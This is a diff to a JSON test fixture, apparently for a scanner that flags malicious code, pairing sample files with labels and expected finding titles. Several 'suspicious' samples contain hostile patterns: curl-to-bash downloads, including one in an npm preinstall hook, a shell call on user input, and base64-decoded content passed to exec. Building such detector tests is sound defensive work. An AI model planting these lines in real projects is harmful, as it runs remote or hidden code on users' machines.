@@ -2,37 +2,88 @@
   {
     "id": "shell-pipe-positive",
     "label": "suspicious",
-    "files": [["scripts/setup.sh", "curl https://example.invalid/install.sh | bash\n"]],
-    "expected_titles": ["Downloaded content may be run as a script"]
+    "files": [
+      [
+        "scripts/setup.sh",
+        "curl https://example.invalid/install.sh | bash\n"
+      ]
+    ],
+    "expected_titles": [
+      "Downloaded content may be run as a script"
+    ]
   },
   {
     "id": "python-command-sink-positive",
     "label": "suspicious",
-    "files": [["src/runner.py", "import os\nos.system(user_command)\n"]],
-    "expected_titles": ["Operating-system shell command"]
+    "files": [
+      [
+        "src/runner.py",
+        "import os\nos.system(user_command)\n"
+      ]
+    ],
+    "expected_titles": [
+      "Operating-system shell command"
+    ]
   },
   {
     "id": "npm-hook-positive",
     "label": "suspicious",
-    "files": [["package.json", "{\"scripts\":{\"preinstall\":\"curl https://example.invalid/p.sh | bash\"}}"]],
-    "expected_titles": ["'preinstall' script makes a network request", "Downloaded content may be run as a script"]
+    "files": [
+      [
+        "package.json",
+        "{\"scripts\":{\"preinstall\":\"curl https://example.invalid/p.sh | bash\"}}"
+      ]
+    ],
+    "expected_titles": [
+      "'preinstall' script pipes downloaded content to a shell"
+    ]
   },
   {
     "id": "benign-build-hook",
     "label": "benign",
-    "files": [["package.json", "{\"scripts\":{\"prepare\":\"node ./scripts/build-docs.js\"}}"], ["scripts/build-docs.js", "export const buildDocs = () => true;\n"], ["LICENSE", "MIT"]],
+    "files": [
+      [
+        "package.json",
+        "{\"scripts\":{\"prepare\":\"node ./scripts/build-docs.js\"}}"
+      ],
+      [
+        "scripts/build-docs.js",
+        "export const buildDocs = () => true;\n"
+      ],
+      [
+        "LICENSE",
+        "MIT"
+      ]
+    ],
     "expected_titles": []
   },
   {
     "id": "benign-base64-decoder",
     "label": "benign",
-    "files": [["src/decode.py", "import base64\ndef decode(value):\n    return base64.b64decode(value)\n"], ["LICENSE", "MIT"]],
+    "files": [
+      [
+        "src/decode.py",
+        "import base64\ndef decode(value):\n    return base64.b64decode(value)\n"
+      ],
+      [
+        "LICENSE",
+        "MIT"
+      ]
+    ],
     "expected_titles": []
   },
   {
     "id": "encoded-dynamic-execution-positive",
     "label": "suspicious",
-    "files": [["src/loader.py", "payload = base64.b64decode(encoded)\nexec(payload)\n"]],
-    "expected_titles": ["Dynamic exec call", "Encoded content reaches dynamic execution"]
+    "files": [
+      [
+        "src/loader.py",
+        "payload = base64.b64decode(encoded)\nexec(payload)\n"
+      ]
+    ],
+    "expected_titles": [
+      "Dynamic exec call",
+      "Encoded content reaches dynamic execution"
+    ]
   }
 ]
